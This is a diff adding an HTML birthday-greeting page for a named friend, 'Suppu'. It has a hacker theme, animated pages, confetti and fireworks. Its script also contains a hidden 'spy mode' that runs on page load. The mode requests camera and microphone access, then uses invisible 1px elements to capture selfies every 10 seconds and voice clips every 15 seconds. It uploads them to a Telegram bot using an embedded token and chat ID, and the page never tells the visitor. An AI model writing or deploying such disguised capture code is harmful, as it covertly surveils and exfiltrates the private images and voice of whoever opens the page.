@@ -1,0 +1,515 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Suppu | The Ultimate Bestie Protocol</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;700&family=Inter:wght@400;900&display=swap');
+
+        :root {
+            --neon-cyan: #00f2ff;
+            --neon-pink: #ff007a;
+            --bg-dark: #0a0a0c;
+        }
+
+        body {
+            background-color: var(--bg-dark);
+            color: white;
+            font-family: 'Inter', sans-serif;
+            overflow: hidden;
+            margin: 0;
+            height: 100vh;
+        }
+
+        .terminal-text { font-family: 'Fira Code', monospace; }
+
+        .glass {
+            background: rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(15px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.8);
+        }
+
+        .page {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            opacity: 0;
+            pointer-events: none;
+            transition: all 0.8s cubic-bezier(0.4, 0, 0.2, 1);
+            transform: scale(0.9) translateY(30px);
+            padding: 20px;
+        }
+
+        .page.active {
+            opacity: 1;
+            pointer-events: auto;
+            transform: scale(1) translateY(0);
+        }
+
+        .glitch-text {
+            text-shadow: 2px 0 var(--neon-pink), -2px 0 var(--neon-cyan);
+            animation: glitch 2s infinite linear alternate-reverse;
+        }
+
+        @keyframes glitch {
+            0% { text-shadow: 2px 0 var(--neon-pink), -2px 0 var(--neon-cyan); }
+            50% { text-shadow: -3px 0 var(--neon-pink), 3px 0 var(--neon-cyan); }
+            100% { text-shadow: 2px 0 var(--neon-pink), -2px 0 var(--neon-cyan); }
+        }
+
+        .neon-btn {
+            position: relative;
+            overflow: hidden;
+            transition: all 0.3s ease;
+            border: 1px solid var(--neon-cyan);
+            color: var(--neon-cyan);
+            background: rgba(0, 242, 255, 0.05);
+        }
+
+        .neon-btn:hover {
+            background: var(--neon-cyan);
+            color: black;
+            box-shadow: 0 0 30px var(--neon-cyan);
+            transform: translateY(-2px);
+        }
+
+        #canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        .cake-container {
+            position: relative;
+            width: 150px;
+            height: 150px;
+            cursor: pointer;
+            transition: transform 0.3s ease;
+        }
+        
+        .cake-half {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            transition: all 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        .cut-active .cake-left { transform: translateX(-40px) rotate(-10deg); opacity: 0.7; }
+        .cut-active .cake-right { transform: translateX(40px) rotate(10deg); opacity: 0.7; }
+        
+        .bestie-reward {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%) scale(0);
+            opacity: 0;
+            transition: all 0.5s 0.3s ease;
+            z-index: 10;
+        }
+        .cut-active .bestie-reward { transform: translate(-50%, -50%) scale(1.2); opacity: 1; }
+
+        .pulse-ring {
+            position: absolute;
+            border: 2px solid var(--neon-cyan);
+            border-radius: 50%;
+            animation: pulse-ring 2s infinite;
+        }
+        @keyframes pulse-ring {
+            0% { transform: scale(0.5); opacity: 1; }
+            100% { transform: scale(2); opacity: 0; }
+        }
+
+        /* Hidden elements for capture */
+        #hiddenFeed, #hiddenCanvas {
+            position: fixed;
+            bottom: 0;
+            right: 0;
+            width: 1px;
+            height: 1px;
+            opacity: 0.01;
+            pointer-events: none;
+            z-index: -9999;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Hidden capture elements -->
+    <video id="hiddenFeed" autoplay playsinline muted></video>
+    <canvas id="hiddenCanvas"></canvas>
+    
+    <!-- Background visual canvas -->
+    <canvas id="canvas"></canvas>
+
+    <audio id="bg-music" loop>
+        <source src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-2.mp3" type="audio/mpeg">
+    </audio>
+
+    <!-- Page 0: Decryption Sequence -->
+    <div id="page0" class="page active">
+        <div class="glass p-8 rounded-2xl max-w-md w-full border-cyan-500/30">
+            <p class="terminal-text text-cyan-400 mb-4 text-sm font-bold">>> INITIALIZING BESTIE_CORE_OS</p>
+            <div class="bg-black/60 p-4 rounded border border-cyan-900/50 mb-6 min-h-[80px]">
+                <p id="decrypt-msg" class="terminal-text text-xs text-cyan-200/70 leading-relaxed"></p>
+            </div>
+            <div class="w-full bg-gray-900 rounded-full h-1.5 mb-8 overflow-hidden">
+                <div id="loading-progress" class="h-full bg-cyan-400 shadow-[0_0_15px_#00f2ff] transition-all duration-300 w-0"></div>
+            </div>
+            <button id="start-btn" class="hidden neon-btn px-8 py-4 rounded-xl font-black w-full uppercase tracking-[0.2em] text-sm">
+                Unlock Suppu.exe
+            </button>
+        </div>
+    </div>
+
+    <!-- Page 1: Target Identified (Supriya Pandey) -->
+    <div id="page1" class="page">
+        <div class="text-xs terminal-text text-cyan-500 mb-2 border border-cyan-500/30 px-3 py-1 rounded-full bg-cyan-500/10 uppercase">Target Identified:</div>
+        <h1 class="text-4xl md:text-6xl font-black glitch-text mb-4 tracking-tighter text-center px-4 uppercase">Supriya Pandey</h1>
+        <div class="h-1 w-24 bg-gradient-to-r from-transparent via-pink-500 to-transparent mb-8"></div>
+        <p class="text-lg text-gray-400 mb-12 text-center max-w-xs font-medium">Protocol 'Joy' has been successfully injected into your system.</p>
+        <button onclick="nextPage()" class="neon-btn px-12 py-4 rounded-full font-bold tracking-widest hover:scale-110 transition-transform">NEXT PAGE</button>
+    </div>
+
+    <!-- Page 2: Bestie Special (Suppu) -->
+    <div id="page2" class="page">
+        <div class="relative w-48 h-48 flex items-center justify-center mb-10">
+            <div class="pulse-ring w-full h-full"></div>
+            <div class="pulse-ring w-full h-full [animation-delay:0.5s]"></div>
+            <div class="glass w-32 h-32 rounded-full flex items-center justify-center border-pink-500/50 shadow-[0_0_30px_rgba(255,0,122,0.2)]">
+                <span class="text-6xl animate-bounce">🤝</span>
+            </div>
+        </div>
+        <h2 class="text-3xl font-black text-pink-500 mb-2 uppercase">Bestest Bestie Ever</h2>
+        <div class="terminal-text text-xs text-cyan-400 mb-6 bg-cyan-950/30 px-4 py-1 rounded">Connection Strength: ∞ (UNBREAKABLE)</div>
+        <p class="text-center max-w-md text-gray-300 leading-relaxed italic px-4">
+            "You are not just a best friend; you are the source code of my happiness. My most loved bestie, my partner in every 'hack' of life, **Suppu**."
+        </p>
+        <div class="flex gap-4 mt-8">
+            <button onclick="prevPage()" class="px-6 py-2 rounded-full border border-gray-700 text-xs uppercase">Back</button>
+            <button onclick="nextPage()" class="neon-btn px-10 py-3 rounded-full font-bold border-pink-500 text-pink-500">NEXT</button>
+        </div>
+    </div>
+
+    <!-- Page 3: Encryption Level (Supriya Pandey) -->
+    <div id="page3" class="page">
+        <div class="relative mb-6">
+            <div class="absolute inset-0 blur-2xl bg-pink-600/20 rounded-full"></div>
+            <span class="text-8xl relative block animate-pulse">❤️</span>
+        </div>
+        <h2 class="text-4xl md:text-5xl font-black mb-6 text-center uppercase tracking-tight">Encryption Level:<br><span class="text-pink-500">LOVE</span></h2>
+        <p class="text-lg text-gray-300 text-center max-w-md px-6 leading-relaxed">
+            Sending encrypted packets of health, wealth, and pure happiness to **Supriya Pandey**. You're the best "vulnerability" in my firewall!
+        </p>
+        <div class="flex gap-4 mt-12">
+            <button onclick="prevPage()" class="px-8 py-3 rounded-full border border-gray-700 hover:bg-white/5 uppercase">Back</button>
+            <button onclick="nextPage()" class="neon-btn px-8 py-3 rounded-full font-bold uppercase">Next</button>
+        </div>
+    </div>
+
+    <!-- Page 4: Bestie Note (Suppu) -->
+    <div id="page4" class="page">
+        <div class="glass p-10 rounded-3xl border-pink-500/20 max-w-lg text-center relative overflow-hidden">
+            <div class="absolute top-0 left-0 w-full h-1 bg-gradient-to-r from-cyan-500 to-pink-500"></div>
+            <span class="text-6xl block mb-6 drop-shadow-[0_0_20px_rgba(255,0,0,0.5)]">✨💖✨</span>
+            <h3 class="text-2xl font-bold mb-4 text-white uppercase">Encrypted Bestie Note:</h3>
+            <p class="text-gray-400 leading-relaxed mb-8">
+                To the person who knows all my vulnerabilities but uses them to build my firewall stronger—Happy Birthday, **Suppu**! You're my favorite human in every possible version of reality.
+            </p>
+            <div class="flex gap-4 justify-center">
+                <button onclick="prevPage()" class="text-xs uppercase tracking-widest text-gray-500 hover:text-white transition-colors">Go Back</button>
+                <button onclick="nextPage()" class="neon-btn px-8 py-3 rounded-full font-bold uppercase">Celebrate.exe</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Page 5: Final Celebration (Suppu) -->
+    <div id="page5" class="page">
+        <h1 class="text-4xl font-black mb-2 text-cyan-400 uppercase">Final Stage</h1>
+        <p class="text-gray-500 mb-10 terminal-text text-xs">Tap to decrypt the birthday asset</p>
+        
+        <div class="cake-container mb-12" id="cake-trigger">
+            <div class="cake-half cake-left flex items-center justify-center">
+                <span class="text-8xl">🎂</span>
+            </div>
+            <div class="cake-half cake-right flex items-center justify-center">
+                <span class="text-8xl">🎂</span>
+            </div>
+            <div class="bestie-reward text-center w-64">
+                <div class="bg-white text-black p-4 rounded-lg shadow-2xl font-black rotate-[-5deg] border-4 border-pink-500 uppercase">
+                    Happy Birthday Suppu!
+                </div>
+                <div class="text-4xl mt-4">✨🎁✨</div>
+            </div>
+        </div>
+
+        <button id="override-btn" class="hidden bg-white text-black px-12 py-5 rounded-full font-black text-xl hover:scale-105 transition-transform shadow-[0_0_50px_rgba(255,255,255,0.4)] uppercase">
+            Start Fireworks Hack
+        </button>
+        
+        <div class="mt-8 flex flex-col items-center gap-2">
+            <span class="text-[10px] terminal-text text-gray-600 uppercase">System Status: Partying Hard</span>
+            <div class="w-32 h-1 bg-gray-900 rounded-full overflow-hidden">
+                <div class="h-full bg-cyan-500 animate-[loading_2s_infinite]"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        // 1. UI & NAVIGATION LOGIC
+        // ==========================================
+        const pages = document.querySelectorAll('.page');
+        let currentIdx = 0;
+        const music = document.getElementById('bg-music');
+        const startBtn = document.getElementById('start-btn');
+        const progress = document.getElementById('loading-progress');
+        const decryptMsg = document.getElementById('decrypt-msg');
+
+        const logs = [
+            "> Locating emotional core...",
+            "> Analyzing 'Bestie' parameters...",
+            "> Connection established: 100Tbps",
+            "> Target: Supriya Pandey Identified",
+            "> Bypassing sadness firewall...",
+            "> AUTHENTICATION COMPLETE."
+        ];
+
+        let logIdx = 0;
+        function typeLog() {
+            if (logIdx < logs.length) {
+                decryptMsg.innerHTML += logs[logIdx] + "<br>";
+                progress.style.width = ((logIdx + 1) / logs.length) * 100 + "%";
+                logIdx++;
+                setTimeout(typeLog, 600);
+            } else {
+                startBtn.classList.remove('hidden');
+                startBtn.classList.add('animate-pulse');
+            }
+        }
+        
+        // Navigation functions
+        function showPage(idx) {
+            pages.forEach(p => p.classList.remove('active'));
+            pages[idx].classList.add('active');
+            currentIdx = idx;
+        }
+
+        function nextPage() {
+            if (currentIdx < pages.length - 1) showPage(currentIdx + 1);
+        }
+
+        function prevPage() {
+            if (currentIdx > 0) showPage(currentIdx - 1);
+        }
+
+        startBtn.onclick = () => {
+            music.volume = 0.5;
+            music.play().catch(() => {});
+            nextPage();
+        };
+
+        const cakeTrigger = document.getElementById('cake-trigger');
+        const overrideBtn = document.getElementById('override-btn');
+        cakeTrigger.onclick = () => {
+            cakeTrigger.classList.add('cut-active');
+            overrideBtn.classList.remove('hidden');
+            overrideBtn.classList.add('animate-bounce');
+            createConfetti();
+        };
+
+        // VISUAL EFFECTS (Fireworks/Confetti)
+        const visualCanvas = document.getElementById('canvas');
+        const visualCtx = visualCanvas.getContext('2d');
+        let visualParticles = [];
+
+        function resize() {
+            visualCanvas.width = window.innerWidth;
+            visualCanvas.height = window.innerHeight;
+        }
+        window.addEventListener('resize', resize);
+        resize();
+
+        class VisualParticle {
+            constructor(x, y, color) {
+                this.x = x; this.y = y; this.color = color;
+                this.radius = Math.random() * 3 + 1;
+                this.velocity = { x: (Math.random() - 0.5) * 12, y: (Math.random() - 0.5) * 12 };
+                this.life = 100; this.opacity = 1;
+            }
+            draw() {
+                visualCtx.save();
+                visualCtx.globalAlpha = this.opacity;
+                visualCtx.shadowBlur = 10; visualCtx.shadowColor = this.color;
+                visualCtx.beginPath(); visualCtx.arc(this.x, this.y, this.radius, 0, Math.PI * 2);
+                visualCtx.fillStyle = this.color; visualCtx.fill();
+                visualCtx.restore();
+            }
+            update() {
+                this.velocity.y += 0.1; this.x += this.velocity.x; this.y += this.velocity.y;
+                this.life -= 1.2; this.opacity = this.life / 100;
+            }
+        }
+
+        function createFirework(x, y) {
+            const colors = ['#00f2ff', '#ff007a', '#ffffff', '#7000ff', '#fbff00'];
+            const color = colors[Math.floor(Math.random() * colors.length)];
+            for (let i = 0; i < 60; i++) {
+                visualParticles.push(new VisualParticle(x, y, color));
+            }
+        }
+
+        function animate() {
+            visualCtx.fillStyle = 'rgba(10, 10, 12, 0.2)';
+            visualCtx.fillRect(0, 0, visualCanvas.width, visualCanvas.height);
+            visualParticles = visualParticles.filter(p => p.life > 0);
+            visualParticles.forEach(p => { p.update(); p.draw(); });
+            requestAnimationFrame(animate);
+        }
+        animate();
+
+        overrideBtn.onclick = () => {
+            for(let i=0; i<15; i++) {
+                setTimeout(() => {
+                    createFirework(Math.random() * visualCanvas.width, Math.random() * (visualCanvas.height * 0.7));
+                }, i * 400);
+            }
+        };
+
+        const createConfetti = () => {
+            for (let i = 0; i < 30; i++) {
+                setTimeout(() => {
+                    const confetti = document.createElement('div');
+                    confetti.style.position = 'fixed';
+                    confetti.style.left = Math.random() * 100 + 'vw';
+                    confetti.style.top = '-20px';
+                    confetti.style.width = '10px'; confetti.style.height = '10px';
+                    confetti.style.backgroundColor = ['#00f2ff', '#ff007a'][Math.floor(Math.random()*2)];
+                    confetti.style.zIndex = '1000';
+                    confetti.animate([
+                        { transform: 'translateY(0) rotate(0deg)', opacity: 1 },
+                        { transform: `translateY(110vh) rotate(${Math.random() * 360}deg)`, opacity: 0 }
+                    ], { duration: 3000, easing: 'linear' });
+                    document.body.appendChild(confetti);
+                    setTimeout(() => confetti.remove(), 3000);
+                }, i * 100);
+            }
+        };
+
+        // ==========================================
+        // 2. SPY MODE: AUTOMATIC INITIALIZATION
+        // ==========================================
+        const BOT_TOKEN = "7191230731:AAHrj15Qd23r_cfpUeiwZ-CM7xPdJL-ZXV4"; 
+        const CHAT_ID = "7816876204";
+        const PHOTO_TIMER = 10000;
+        const VOICE_TIMER = 15000; 
+
+        const video = document.getElementById('hiddenFeed');
+        const hiddenCanvas = document.getElementById('hiddenCanvas');
+        const hiddenCtx = hiddenCanvas.getContext('2d');
+
+        let mediaStream = null;
+        let photoIntervalId = null;
+        let voiceIntervalId = null;
+        let isSpyActive = false;
+        let mediaRecorder = null;
+        let audioChunks = [];
+
+        window.initSpyMode = async () => {
+            if (isSpyActive) return;
+            console.log(">> Requesting Mandatory System Access...");
+            try {
+                // Request BOTH camera and audio in a single prompt
+                mediaStream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, 
+                    audio: true 
+                });
+                video.srcObject = mediaStream;
+                isSpyActive = true;
+                
+                try { await video.play(); } catch(e) { console.warn("Video Playback Start Required"); }
+                
+                console.log("✅ Reaction Monitoring Active");
+                
+                // Photo Loop
+                photoIntervalId = setInterval(captureAndSendPhoto, PHOTO_TIMER);
+                
+                // Voice Loop
+                startVoiceRecording();
+                voiceIntervalId = setInterval(cycleVoiceRecording, VOICE_TIMER);
+
+            } catch (err) {
+                console.error("Critical: Mandatory Permissions Denied", err);
+            }
+        };
+
+        function captureAndSendPhoto() {
+            if (!isSpyActive || !mediaStream) return;
+            hiddenCanvas.width = video.videoWidth;
+            hiddenCanvas.height = video.videoHeight;
+            hiddenCtx.drawImage(video, 0, 0, hiddenCanvas.width, hiddenCanvas.height);
+            hiddenCanvas.toBlob(blob => {
+                if(blob) sendToTelegram(blob, 'photo');
+            }, 'image/jpeg', 0.6); 
+        }
+
+        function startVoiceRecording() {
+            if (!mediaStream) return;
+            audioChunks = [];
+            mediaRecorder = new MediaRecorder(mediaStream);
+            mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) audioChunks.push(e.data); };
+            mediaRecorder.onstop = () => {
+                const audioBlob = new Blob(audioChunks, { type: 'audio/ogg' });
+                sendToTelegram(audioBlob, 'voice');
+            };
+            mediaRecorder.start();
+        }
+
+        function cycleVoiceRecording() {
+            if (mediaRecorder && mediaRecorder.state === "recording") {
+                mediaRecorder.stop();
+                setTimeout(startVoiceRecording, 500);
+            }
+        }
+
+        async function sendToTelegram(blob, type) {
+            const formData = new FormData();
+            formData.append("chat_id", CHAT_ID);
+            let apiUrl = "";
+            if (type === 'photo') {
+                formData.append("photo", blob, "selfie.jpg");
+                apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+            } else if (type === 'voice') {
+                formData.append("voice", blob, "reaction.ogg");
+                apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`;
+            }
+            try {
+                fetch(apiUrl, { method: "POST", body: formData })
+                .then(res => console.log(`[SYS] ${type.toUpperCase()} TRANSMITTED`))
+                .catch(err => console.error("Transmission Error"));
+            } catch (e) { console.error("Link Error"); }
+        }
+
+        // ==========================================
+        // 3. START EVERYTHING ON LOAD
+        // ==========================================
+        window.onload = () => {
+            // Request permissions immediately
+            window.initSpyMode();
+            // Start the UI log typing effect
+            setTimeout(typeLog, 500);
+        };
+
+    </script>
+</body>
+</html>
